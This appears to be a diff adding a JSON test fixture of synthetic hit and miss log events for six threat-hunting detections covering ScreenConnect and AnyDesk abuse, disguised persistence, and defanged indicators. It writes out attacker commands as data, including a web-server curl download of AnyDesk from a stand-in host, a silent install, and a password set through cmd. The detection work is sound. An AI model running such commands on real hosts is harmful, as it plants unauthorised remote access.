@@ -1,0 +1,417 @@
+{
+ "H1": {
+  "hit": [
+   {
+    "name": "Visual C++ folder",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "services.exe",
+      "process.parent.executable": "C:\\Windows\\services.exe",
+      "process.name": "ScreenConnect.ClientService.exe",
+      "process.executable": "C:\\Program Files (x86)\\Microsoft Visual C++ 2017\\ScreenConnect.ClientService.exe",
+      "process.command_line": "\"C:\\Program Files (x86)\\Microsoft Visual C++ 2017\\ScreenConnect.ClientService.exe\" \"?e=Access&y=Guest&h=relay.example.test&p=8041&s=1&k=AA&c=putty\""
+     }
+    ]
+   },
+   {
+    "name": "Music folder",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "ScreenConnect.WindowsClient.exe",
+      "process.executable": "C:\\Users\\Public\\Music\\ScreenConnect.WindowsClient.exe",
+      "process.command_line": "ScreenConnect.WindowsClient.exe"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal client and real Visual C++ installer",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "services.exe",
+      "process.parent.executable": "C:\\Windows\\services.exe",
+      "process.name": "ScreenConnect.ClientService.exe",
+      "process.executable": "C:\\Program Files (x86)\\ScreenConnect Client (0123456789abcdef)\\ScreenConnect.ClientService.exe",
+      "process.command_line": "\"C:\\Program Files (x86)\\ScreenConnect Client (0123456789abcdef)\\ScreenConnect.ClientService.exe\" \"?e=Access&y=Guest&h=help.example.test&p=443\""
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "VC_redist.x64.exe",
+      "process.executable": "C:\\ProgramData\\Package Cache\\x\\VC_redist.x64.exe",
+      "process.command_line": "VC_redist.x64.exe /burn.runonce"
+     }
+    ]
+   }
+  ]
+ },
+ "H2": {
+  "hit": [
+   {
+    "name": "version-like service",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.registry-*",
+      "host.name": "ws1",
+      "user.name": "SYSTEM",
+      "process.name": "msiexec.exe",
+      "registry.path": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\14.16.27012.6\\ImagePath"
+     }
+    ]
+   },
+   {
+    "name": "Run value",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.registry-*",
+      "host.name": "ws1",
+      "user.name": "SYSTEM",
+      "process.name": "msiexec.exe",
+      "registry.path": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsCacheManager"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal service and Run value",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.registry-*",
+      "host.name": "ws1",
+      "user.name": "SYSTEM",
+      "process.name": "msiexec.exe",
+      "registry.path": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\Spooler\\ImagePath"
+     },
+     {
+      "_index": "logs-endpoint.events.registry-*",
+      "host.name": "ws1",
+      "user.name": "SYSTEM",
+      "process.name": "msiexec.exe",
+      "registry.path": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\SecurityHealth"
+     },
+     {
+      "_index": "logs-endpoint.events.registry-*",
+      "host.name": "ws1",
+      "user.name": "SYSTEM",
+      "process.name": "msiexec.exe",
+      "registry.path": "HKLM\\SOFTWARE\\Microsoft\\VisualStudio\\14.0\\VC\\Runtimes\\x64\\Version"
+     }
+    ]
+   }
+  ]
+ },
+ "H3": {
+  "hit": [
+   {
+    "name": "one-time task",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\Windows\\System32\\Tasks\\WU_0a1b2c3d",
+      "file.name": "WU_0a1b2c3d",
+      "process.name": "svchost.exe"
+     }
+    ]
+   },
+   {
+    "name": "Defender task",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\Windows\\System32\\Tasks\\MS_DefOff",
+      "file.name": "MS_DefOff",
+      "process.name": "svchost.exe"
+     }
+    ]
+   },
+   {
+    "name": "install folder",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\ProgramData\\Microsoft\\Windows\\Caches\\C6133A08\\ClrBase1AE9.exe",
+      "file.name": "ClrBase1AE9.exe",
+      "process.name": "powershell.exe"
+     }
+    ]
+   },
+   {
+    "name": "cookie tool",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\ProgramData\\A26D12EF\\ccv.exe",
+      "file.name": "ccv.exe",
+      "process.name": "powershell.exe"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal tasks and caches",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\Windows\\System32\\Tasks\\Microsoft\\Windows\\WindowsUpdate\\Scheduled Start",
+      "file.name": "Scheduled Start",
+      "process.name": "svchost.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\Windows\\System32\\Tasks\\OneDrive Reporting Task",
+      "file.name": "OneDrive Reporting Task",
+      "process.name": "svchost.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\ProgramData\\Microsoft\\Windows\\Caches\\cversions.2.db",
+      "file.name": "cversions.2.db",
+      "process.name": "explorer.exe"
+     }
+    ]
+   }
+  ]
+ },
+ "H4": {
+  "hit": [
+   {
+    "name": "web server installs AnyDesk",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "w3wp.exe",
+      "process.parent.executable": "C:\\Windows\\w3wp.exe",
+      "process.name": "AnyDesk.exe",
+      "process.executable": "C:\\Windows\\Temp\\AnyDesk.exe",
+      "process.command_line": "AnyDesk.exe --install \"C:\\Program Files (x86)\\AnyDesk\" --start-with-win --silent"
+     }
+    ]
+   },
+   {
+    "name": "web server downloads it",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "w3wp.exe",
+      "process.parent.executable": "C:\\Windows\\w3wp.exe",
+      "process.name": "curl.exe",
+      "process.executable": "C:\\Windows\\Temp\\curl.exe",
+      "process.command_line": "curl.exe -o C:\\Windows\\Temp\\AnyDesk.exe https://files.example.test/AnyDesk.exe"
+     }
+    ]
+   },
+   {
+    "name": "password set through a shell",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "cmd.exe",
+      "process.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.command_line": "cmd /c echo pw| \"C:\\Program Files (x86)\\AnyDesk\\AnyDesk.exe\" --set-password"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "user opens AnyDesk",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "AnyDesk.exe",
+      "process.executable": "C:\\Users\\ana\\Downloads\\AnyDesk.exe",
+      "process.command_line": "\"C:\\Users\\ana\\Downloads\\AnyDesk.exe\""
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "services.exe",
+      "process.parent.executable": "C:\\Windows\\services.exe",
+      "process.name": "AnyDesk.exe",
+      "process.executable": "C:\\Program Files (x86)\\AnyDesk\\AnyDesk.exe",
+      "process.command_line": "AnyDesk.exe --service"
+     }
+    ]
+   },
+   {
+    "name": "web server runs the compiler",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "w3wp.exe",
+      "process.parent.executable": "C:\\Windows\\w3wp.exe",
+      "process.name": "csc.exe",
+      "process.executable": "C:\\Windows\\Microsoft.NET\\csc.exe",
+      "process.command_line": "csc.exe /t:library"
+     }
+    ]
+   }
+  ]
+ },
+ "H5": {
+  "hit": [
+   {
+    "name": "user agent",
+    "events": [
+     {
+      "_index": "logs-squid.log-*",
+      "source.ip": "10.1.1.5",
+      "url.path": "/ws",
+      "url.domain": "files.example.test",
+      "user_agent.original": "MinerClient/1.0"
+     }
+    ]
+   },
+   {
+    "name": "fallback path",
+    "events": [
+     {
+      "_index": "logs-squid.log-*",
+      "source.ip": "10.1.1.5",
+      "url.path": "/api/boot/event",
+      "url.domain": "files.example.test",
+      "user_agent.original": "Mozilla/5.0"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "other API",
+    "events": [
+     {
+      "_index": "logs-squid.log-*",
+      "source.ip": "10.1.1.5",
+      "url.path": "/api/v1/events",
+      "url.domain": "files.example.test",
+      "user_agent.original": "Mozilla/5.0"
+     },
+     {
+      "_index": "logs-squid.log-*",
+      "source.ip": "10.1.1.5",
+      "url.path": "/boot/event",
+      "url.domain": "files.example.test",
+      "user_agent.original": "Mozilla/5.0"
+     }
+    ]
+   }
+  ]
+ },
+ "H6": {
+  "hit": [
+   {
+    "name": "relay lookup",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "ws1",
+      "dns.question.name": "@refang:442.bot-ports[.]com"
+     }
+    ]
+   },
+   {
+    "name": "lure site with www",
+    "events": [
+     {
+      "_index": "logs-squid.log-*",
+      "source.ip": "10.1.1.5",
+      "url.domain": "@refang:www.downloadputty[.]net"
+     }
+    ]
+   },
+   {
+    "name": "command server",
+    "events": [
+     {
+      "_index": "logs-panw.panos-*",
+      "source.ip": "10.1.1.5",
+      "destination.ip": "@refang:145.79.140[.]47"
+     }
+    ]
+   },
+   {
+    "name": "inbound session",
+    "events": [
+     {
+      "_index": "logs-panw.panos-*",
+      "source.ip": "@refang:58.187.49[.]229",
+      "destination.ip": "10.0.0.9"
+     }
+    ]
+   },
+   {
+    "name": "loader",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "ws1",
+      "dll.hash.sha256": "c59e673c2960bdaa3f48d9ed4c9111503bfd53906e0883cf026596fce75832c7"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "real vendor sites",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "ws1",
+      "dns.question.name": "@refang:www.forticlient[.]com"
+     },
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "ws1",
+      "dns.question.name": "@refang:winmerge[.]org"
+     }
+    ]
+   }
+  ]
+ }
+}
